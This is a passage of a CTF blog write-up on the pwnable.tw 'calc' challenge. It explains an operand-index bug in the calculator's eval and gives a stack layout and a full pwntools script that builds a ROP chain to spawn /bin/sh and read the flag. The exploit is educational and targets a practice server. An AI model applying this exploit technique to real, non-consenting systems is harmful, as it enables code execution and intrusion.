+</tbody>
+</table>
+<p><code>+m-n</code> works the same way and subtracts <code>n</code> instead. Those are the only 2 forms that work, because <code>*</code>, <code>/</code> and <code>%</code> bind tighter than <code>+</code>: in <code>+m*k</code>, the <code>*</code> is stacked on <code>op</code> and applied to <code>m</code> and <code>k</code>, and I checked that <code>+m*k</code> and <code>+m/k</code> both leave <code>pool[m]</code> unchanged. The write isn't clean either, since <code>n</code> stays behind in <code>pool[m+1]</code> 😅</p>
+<h2 id="exploit">Exploit</h2>
+<p>Disassembling <code>calc</code> with <code>objdump</code> shows that it passes <code>ebp-0x5a0</code> to <code>init_pool</code>, so <code>pool[0]</code> sits <code>0x5a4</code> bytes below the return address at <code>ebp+4</code>. The return address is therefore <code>pool[0x5a4 / 4]</code>, which is <code>pool[361]</code>, and the ROP chain goes from there upward:</p>
+<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">stack (after planting the ROP chain)</span><br><span class="line"></span><br><span class="line">offset   pool[]          value       gadget / content</span><br><span class="line">-------  --------------  ----------  ---------------------</span><br><span class="line">+0x40    pool[377]       0x08049a21  int 0x80</span><br><span class="line">+0x3c    pool[376]       0x080ecf80  bss     -&gt; ebx</span><br><span class="line">+0x38    pool[375]       0x00000000  0       -&gt; ecx (argv)</span><br><span class="line">+0x34    pool[374]       0x00000000  0       -&gt; edx (envp)</span><br><span class="line">+0x30    pool[373]       0x080701d0  pop edx ; pop ecx ; pop ebx ; ret</span><br><span class="line">+0x2c    pool[372]       0x0000000b  11      -&gt; eax</span><br><span class="line">+0x28    pool[371]       0x0805c34b  pop eax ; ret</span><br><span class="line">+0x24    pool[370]       0x0809b30d  mov [edx],eax ; ret</span><br><span class="line">+0x20    pool[369]       0x080ecf84  bss+4   -&gt; edx</span><br><span class="line">+0x1c    pool[368]       0x080701aa  pop edx ; ret</span><br><span class="line">+0x18    pool[367]       0x0068732f  &quot;/sh\0&quot; -&gt; eax</span><br><span class="line">+0x14    pool[366]       0x0805c34b  pop eax ; ret</span><br><span class="line">+0x10    pool[365]       0x0809b30d  mov [edx],eax ; ret</span><br><span class="line">+0xc     pool[364]       0x080ecf80  bss     -&gt; edx</span><br><span class="line">+0x8     pool[363]       0x080701aa  pop edx ; ret</span><br><span class="line">+0x4     pool[362]       0x6e69622f  &quot;/bin&quot;  -&gt; eax</span><br><span class="line">+0x0     pool[361]       0x0805c34b  pop eax ; ret</span><br><span class="line">-------  --------------  ----------  ---------------------</span><br><span class="line">(↑ ROP chain, ↓ original frame, untouched)</span><br><span class="line">-0x4     pool[360]                   saved ebp</span><br><span class="line">-0xc     pool[358..359]              padding</span><br><span class="line">-0x10    pool[357]                   canary</span><br><span class="line">-0x410   pool[101..356]              buf (1024 B)</span><br><span class="line">-0x5a0   pool[1..100]                operand slots</span><br><span class="line">-0x5a4   pool[0]                     count = index</span><br></pre></td></tr></table></figure>
+<p>Each 4-byte <code>pool[m]</code> is a slot, and the chain fills 17 of them, <code>pool[361]</code> to <code>pool[377]</code>. Writing a slot is either <code>+m+n</code> or <code>+m-n</code>. To set a slot to <code>target</code>, I compare it with its current value <code>cur</code> and send <code>+m+(target-cur)</code> if <code>target &gt;= cur</code>, or <code>+m-(cur-target)</code> otherwise.</p>
+<p>I don't need to read any slot first. <code>pool[361]</code> starts as <code>0x08049499</code> on every run since the binary isn't PIE, and each write leaves <code>n</code> in the next slot, so as long as I write from low to high, every slot's current value is known.</p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment">#!/usr/bin/env python3</span></span><br><span class="line"><span class="keyword">from</span> pwn <span class="keyword">import</span> *</span><br><span class="line"><span class="keyword">import</span> sys</span><br><span class="line"></span><br><span class="line">context.arch = <span class="string">&#x27;i386&#x27;</span></span><br><span class="line">context.log_level = <span class="string">&#x27;info&#x27;</span></span><br><span class="line"></span><br><span class="line">pop_eax         = <span class="number">0x0805c34b</span>   <span class="comment"># pop eax ; ret</span></span><br><span class="line">pop_edx         = <span class="number">0x080701aa</span>   <span class="comment"># pop edx ; ret</span></span><br><span class="line">pop_edx_ecx_ebx = <span class="number">0x080701d0</span>   <span class="comment"># pop edx ; pop ecx ; pop ebx ; ret</span></span><br><span class="line">mov_edx_eax     = <span class="number">0x0809b30d</span>   <span class="comment"># mov dword ptr [edx], eax ; ret</span></span><br><span class="line">int_0x80        = <span class="number">0x08049a21</span>   <span class="comment"># int 0x80</span></span><br><span class="line">bss             = <span class="number">0x080ecf80</span>   <span class="comment"># .bss</span></span><br><span class="line"></span><br><span class="line">RET_INDEX = <span class="number">361</span>                <span class="comment"># pool[361] == calc()&#x27;s return address</span></span><br><span class="line">RET_VALUE = <span class="number">0x08049499</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># Write &quot;/bin/sh\0&quot; into .bss (the binary has no &quot;/bin/sh&quot; string),</span></span><br><span class="line"><span class="comment"># then call execve(&quot;/bin/sh&quot;, 0, 0).</span></span><br><span class="line">chain = [</span><br><span class="line">    pop_eax, u32(<span class="string">b&#x27;/bin&#x27;</span>),</span><br><span class="line">    pop_edx, bss,</span><br><span class="line">    mov_edx_eax,</span><br><span class="line">    pop_eax, u32(<span class="string">b&#x27;/sh\x00&#x27;</span>),</span><br><span class="line">    pop_edx, bss + <span class="number">4</span>,</span><br><span class="line">    mov_edx_eax,</span><br><span class="line">    pop_eax, <span class="number">11</span>,                      <span class="comment"># __NR_execve</span></span><br><span class="line">    pop_edx_ecx_ebx, <span class="number">0</span>, <span class="number">0</span>, bss,       <span class="comment"># edx=envp=0, ecx=argv=0, ebx=&quot;/bin/sh&quot;</span></span><br><span class="line">    int_0x80,</span><br><span class="line">]</span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">start</span>():</span><br><span class="line">    <span class="keyword">if</span> <span class="built_in">len</span>(sys.argv) &gt; <span class="number">1</span> <span class="keyword">and</span> sys.argv[<span class="number">1</span>].startswith(<span class="string">&#x27;r&#x27;</span>):</span><br><span class="line">        <span class="keyword">return</span> remote(<span class="string">&#x27;chall.pwnable.tw&#x27;</span>, <span class="number">10100</span>)</span><br><span class="line">    <span class="keyword">return</span> process(<span class="string">&#x27;./calc&#x27;</span>)</span><br><span class="line"></span><br><span class="line">io = start()</span><br><span class="line">io.recvuntil(<span class="string">b&#x27;=== Welcome to SECPROG calculator ===\n&#x27;</span>)</span><br><span class="line"></span><br><span class="line">cur = RET_VALUE</span><br><span class="line"><span class="keyword">for</span> i, target <span class="keyword">in</span> <span class="built_in">enumerate</span>(chain):</span><br><span class="line">    <span class="keyword">if</span> target &gt;= cur:</span><br><span class="line">        op, n = (<span class="string">b&#x27;+&#x27;</span>, target - cur)</span><br><span class="line">    <span class="keyword">else</span>:</span><br><span class="line">        op, n = (<span class="string">b&#x27;-&#x27;</span>, cur - target)</span><br><span class="line">    io.sendline(<span class="string">b&#x27;+%d%s%d&#x27;</span> % (RET_INDEX + i, op, n))</span><br><span class="line">    io.recvline()</span><br><span class="line">    cur = n</span><br><span class="line"></span><br><span class="line"><span class="comment"># An empty line makes get_expr() return 0, so calc() returns into the chain.</span></span><br><span class="line">io.sendline(<span class="string">b&#x27;&#x27;</span>)</span><br><span class="line">log.success(<span class="string">&#x27;ROP planted (+/- only)&#x27;</span>)</span><br><span class="line">io.sendline(<span class="string">b&#x27;cat /home/calc/flag&#x27;</span>)</span><br><span class="line">io.interactive()</span><br></pre></td></tr></table></figure>
+<h2 id="wrap-up">Wrap-up</h2>
+<p>The root cause is that <code>parse_expr</code> accepts an expression that starts with an operator, so <code>eval</code> uses <code>pool[0]</code>, the operand count that also serves as the index, as an operand. That turns <code>+m</code> into a read of <code>pool[m]</code>, and <code>+m+n</code> and <code>+m-n</code> into adding to or subtracting from it. The binary isn't PIE, so the return address in <code>pool[361]</code> always starts as <code>0x08049499</code>, and each write leaves a known <code>n</code> in the next slot, which let me compute the whole ROP chain without leaking anything.</p>
+</article><div class="post-copyright"><div class="post-copyright__author"><span class="post-copyright-meta">Author: </span><span class="post-copyright-info"><a href="https://sharkkcode.github.io">Sharkkcode</a></span></div><div class="post-copyright__type"><span class="post-copyright-meta">Link: </span><span class="post-copyright-info"><a href="https://sharkkcode.github.io/2026/12/11/pwnable-tw-%E2%80%94-calc/">https://sharkkcode.github.io/2026/12/11/pwnable-tw-%E2%80%94-calc/</a></span></div><div class="post-copyright__notice"><span class="post-copyright-meta">Copyright Notice: </span><span class="post-copyright-info">All articles in this blog are licensed under <a target="_blank" rel="noopener" href="https://creativecommons.org/licenses/by-nc-sa/4.0/">CC BY-NC-SA 4.0</a> unless stating additionally.</span></div></div><div class="tag_share"><div class="post-meta__tag-list"><a class="post-meta__tags" href="/tags/CTF/">CTF</a><a class="post-meta__tags" href="/tags/PWN/">PWN</a></div><div class="post_share"></div></div><nav class="pagination-post" id="pagination"><div class="next-post pull-full"><a href="/2026/12/11/pwnable-tw-%E2%80%94-orw/"><img class="next-cover" src="/img/wall.jpg" onerror="onerror=null;src='/img/404.jpg'" alt="cover of next post"><div class="pagination-info"><div class="label">Next Post</div><div class="next_info">pwnable.tw — orw</div></div></a></div></nav><div class="relatedPosts"><div class="headline"><i class="fas fa-thumbs-up fa-fw"></i><span>Related Articles</span></div><div class="relatedPosts-list"><div><a href="/2022/07/23/pwnable-tw-start/" title="pwnable tw start"><img class="cover" src="/img/wall.jpg" alt="cover"><div class="content is-center"><div class="date"><i class="far fa-calendar-alt fa-fw"></i> 2022-07-23</div><div class="title">pwnable tw start</div></div></a></div><div><a href="/2026/12/11/pwnable-tw-%E2%80%94-orw/" title="pwnable.tw — orw"><img class="cover" src="/img/wall.jpg" alt="cover"><div class="content is-center"><div class="date"><i class="far fa-calendar-alt fa-fw"></i> 2026-12-11</div><div class="title">pwnable.tw — orw</div></div></a></div><div><a href="/2023/02/08/2019-Trendmicro-CTF-Wildcard-400/" title="2019 Trendmicro CTF Wildcard 400"><img class="cover" src="/img/wall.jpg" alt="cover"><div class="content is-center"><div class="date"><i class="far fa-calendar-alt fa-fw"></i> 2023-02-08</div><div class="title">2019 Trendmicro CTF Wildcard 400</div></div></a></div><div><a href="/2022/07/21/CTF-Introduction/" title="CTF Introduction"><img class="cover" src="/img/wall.jpg" alt="cover"><div class="content is-center"><div class="date"><i class="far fa-calendar-alt fa-fw"></i> 2022-07-21</div><div class="title">CTF Introduction</div></div></a></div><div><a href="/2022/08/16/SHELL-CTF-2022/" title="SHELL CTF 2022"><img class="cover" src="/img/wall.jpg" alt="cover"><div class="content is-center"><div class="date"><i class="far fa-calendar-alt fa-fw"></i> 2022-08-16</div><div class="title">SHELL CTF 2022</div></div></a></div><div><a href="/2024/09/13/CSAW-CTF-Qualification-Round-2024-Writeups/" title="CSAW CTF Qualification Round 2024 Writeups"><img class="cover" src="/img/wall.jpg" alt="cover"><div class="content is-center"><div class="date"><i class="far fa-calendar-alt fa-fw"></i> 2024-09-13</div><div class="title">CSAW CTF Qualification Round 2024 Writeups</div></div></a></div></div></div></div><div class="aside-content" id="aside-content"><div class="card-widget card-info"><div class="is-center"><div class="avatar-img"><img src="/img/fishingcat.jpg" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar"/></div><div class="author-info__name">Sharkkcode</div><div class="author-info__description">Keep Learning</div></div><div class="card-info-data site-data is-center"><a href="/archives/"><div class="headline">Articles</div><div class="length-num">50</div></a><a href="/tags/"><div class="headline">Tags</div><div class="length-num">20</div></a><a href="/categories/"><div class="headline">Categories</div><div class="length-num">5</div></a></div><a id="card-info-btn" target="_blank" rel="noopener" href="https://github.com/Sharkkcode"><i class="fab fa-github"></i><span>Follow Me</span></a></div><div class="card-widget card-announcement"><div class="item-headline"><i class="fas fa-bullhorn fa-shake"></i><span>Announcement</span></div><div class="announcement_content">This is my BLOG ~~~</div></div><div class="sticky_layout"><div class="card-widget" id="card-toc"><div class="item-headline"><i class="fas fa-stream"></i><span>Catalog</span><span class="toc-percentage"></span></div><div class="toc-content"><ol class="toc"><li class="toc-item toc-level-1"><a class="toc-link" href="#pwnable.tw-calc"><span class="toc-number">1.</span> <span class="toc-text">pwnable.tw — calc</span></a><ol class="toc-child"><li class="toc-item toc-level-2"><a class="toc-link" href="#challenge"><span class="toc-number">1.1.</span> <span class="toc-text">Challenge</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#basic-observations"><span class="toc-number">1.1.1.</span> <span class="toc-text">Basic observations</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#reverse-engineering"><span class="toc-number">1.2.</span> <span class="toc-text">Reverse engineering</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#main"><span class="toc-number">1.2.1.</span> <span class="toc-text">main</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#calc"><span class="toc-number">1.2.2.</span> <span class="toc-text">calc</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#get_expr"><span class="toc-number">1.2.3.</span> <span class="toc-text">get_expr</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#init_pool"><span class="toc-number">1.2.4.</span> <span class="toc-text">init_pool</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#parse_expr"><span class="toc-number">1.2.5.</span> <span class="toc-text">parse_expr</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#eval"><span class="toc-number">1.2.6.</span> <span class="toc-text">eval</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#exploit"><span class="toc-number">1.3.</span> <span class="toc-text">Exploit</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#wrap-up"><span class="toc-number">1.4.</span> <span class="toc-text">Wrap-up</span></a></li></ol></li></ol></div></div><div class="card-widget card-recent-post"><div class="item-headline"><i class="fas fa-history"></i><span>Recent Post</span></div><div class="aside-list"><div class="aside-list-item"><a class="thumbnail" href="/2026/12/11/pwnable-tw-%E2%80%94-calc/" title="pwnable.tw — calc"><img src="/img/wall.jpg" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="pwnable.tw — calc"/></a><div class="content"><a class="title" href="/2026/12/11/pwnable-tw-%E2%80%94-calc/" title="pwnable.tw — calc">pwnable.tw — calc</a><time datetime="2026-12-11T03:43:28.000Z" title="Created 2026-12-11 11:43:28">2026-12-11</time></div></div><div class="aside-list-item"><a class="thumbnail" href="/2026/12/11/pwnable-tw-%E2%80%94-orw/" title="pwnable.tw — orw"><img src="/img/wall.jpg" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="pwnable.tw — orw"/></a><div class="content"><a class="title" href="/2026/12/11/pwnable-tw-%E2%80%94-orw/" title="pwnable.tw — orw">pwnable.tw — orw</a><time datetime="2026-12-11T03:39:03.000Z" title="Created 2026-12-11 11:39:03">2026-12-11</time></div></div><div class="aside-list-item"><a class="thumbnail" href="/2026/11/05/%E8%B1%86%E8%8E%8A/" title="豆莊"><img src="/img/wall.jpg" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="豆莊"/></a><div class="content"><a class="title" href="/2026/11/05/%E8%B1%86%E8%8E%8A/" title="豆莊">豆莊</a><time datetime="2026-11-05T08:02:28.000Z" title="Created 2026-11-05 16:02:28">2026-11-05</time></div></div><div class="aside-list-item"><a class="thumbnail" href="/2026/10/25/%E7%94%A8%E6%9C%89%E9%99%90%E7%8B%80%E6%85%8B%E6%A9%9F%E8%A7%A3-LeetCode-65-Valid-Number/" title="用有限狀態機解 LeetCode 65 Valid Number"><img src="/img/wall.jpg" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="用有限狀態機解 LeetCode 65 Valid Number"/></a><div class="content"><a class="title" href="/2026/10/25/%E7%94%A8%E6%9C%89%E9%99%90%E7%8B%80%E6%85%8B%E6%A9%9F%E8%A7%A3-LeetCode-65-Valid-Number/" title="用有限狀態機解 LeetCode 65 Valid Number">用有限狀態機解 LeetCode 65 Valid Number</a><time datetime="2026-10-25T06:42:38.000Z" title="Created 2026-10-25 14:42:38">2026-10-25</time></div></div><div class="aside-list-item"><a class="thumbnail" href="/2026/10/22/HTB-Titanic/" title="HTB Titanic"><img src="/img/wall.jpg" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="HTB Titanic"/></a><div class="content"><a class="title" href="/2026/10/22/HTB-Titanic/" title="HTB Titanic">HTB Titanic</a><time datetime="2026-10-22T14:15:34.000Z" title="Created 2026-10-22 22:15:34">2026-10-22</time></div></div></div></div></div></div></main><footer id="footer"><div id="footer-wrap"><div class="copyright">&copy;2020 - 2026 By Sharkkcode</div><div class="framework-info"><span>Framework </span><a target="_blank" rel="noopener" href="https://hexo.io">Hexo</a><span class="footer-separator">|</span><span>Theme </span><a target="_blank" rel="noopener" href="https://github.com/jerryc127/hexo-theme-butterfly">Butterfly</a></div></div></footer></div><div id="rightside"><div id="rightside-config-hide"><button id="readmode" type="button" title="Read Mode"><i class="fas fa-book-open"></i></button><button id="darkmode" type="button" title="Switch Between Light And Dark Mode"><i class="fas fa-adjust"></i></button><button id="hide-aside-btn" type="button" title="Toggle between single-column and double-column"><i class="fas fa-arrows-alt-h"></i></button></div><div id="rightside-config-show"><button id="rightside_config" type="button" title="Setting"><i class="fas fa-cog fa-spin"></i></button><button class="close" id="mobile-toc-button" type="button" title="Table Of Contents"><i class="fas fa-list-ul"></i></button><button id="go-up" type="button" title="Back To Top"><i class="fas fa-arrow-up"></i></button></div></div><div><script src="/js/utils.js"></script><script src="/js/main.js"></script><script src="https://cdn.jsdelivr.net/npm/@fancyapps/ui/dist/fancybox.umd.min.js"></script><div class="js-pjax"><script>if (!window.MathJax) {
+  window.MathJax = {
+    tex: {
+      inlineMath: [ ['$','$'], ["\\(","\\)"]],
+      tags: 'ams'
+    },
+    chtml: {
+      scale: 1.2
+    },
+    options: {
+      renderActions: {
+        findScript: [10, doc => {
+          for (const node of document.querySelectorAll('script[type^="math/tex"]')) {
+            const display = !!node.type.match(/; *mode=display/)
+            const math = new doc.options.MathItem(node.textContent, doc.inputJax[0], display)
+            const text = document.createTextNode('')
+            node.parentNode.replaceChild(text, node)
+            math.start = {node: text, delim: '', n: 0}
+            math.end = {node: text, delim: '', n: 0}
+            doc.math.push(math)
+          }
+        }, ''],
+        insertScript: [200, () => {
+          document.querySelectorAll('mjx-container:not\([display]\)').forEach(node => {
+            const target = node.parentNode
+            if (target.nodeName.toLowerCase() === 'li') {
+              target.parentNode.classList.add('has-jax')
+            } else {
+              target.classList.add('has-jax')
+            }
+          });
+        }, '', false]
+      }
+    }
+  }
+  
+  const script = document.createElement('script')
+  script.src = 'https://cdn.jsdelivr.net/npm/mathjax/es5/tex-mml-chtml.min.js'
+  script.id = 'MathJax-script'
+  script.async = true
+  document.head.appendChild(script)
+} else {
+  MathJax.startup.document.state(0)
+  MathJax.texReset()
+  MathJax.typeset()
+}</script><script>(() => {
+  const $mermaidWrap = document.querySelectorAll('#article-container .mermaid-wrap')
+  if ($mermaidWrap.length) {
+    window.runMermaid = () => {
+      window.loadMermaid = true
+      const theme = document.documentElement.getAttribute('data-theme') === 'dark' ? 'dark' : 'default'
+
+      Array.from($mermaidWrap).forEach((item, index) => {
+        const mermaidSrc = item.firstElementChild
+        const mermaidThemeConfig = '%%{init:{ \'theme\':\'' + theme + '\'}}%%\n'
+        const mermaidID = 'mermaid-' + index
+        const mermaidDefinition = mermaidThemeConfig + mermaidSrc.textContent
+        mermaid.mermaidAPI.render(mermaidID, mermaidDefinition, (svgCode) => {
+          mermaidSrc.insertAdjacentHTML('afterend', svgCode)
+        })
+      })
+    }
+
+    const loadMermaid = () => {
+      window.loadMermaid ? runMermaid() : getScript('https://cdn.jsdelivr.net/npm/mermaid/dist/mermaid.min.js').then(runMermaid)
+    }
+
+    window.pjax ? loadMermaid() : document.addEventListener('DOMContentLoaded', loadMermaid)
+  }
+})()</script></div><script async data-pjax src="//busuanzi.ibruce.info/busuanzi/2.3/busuanzi.pure.mini.js"></script></div></body></html>
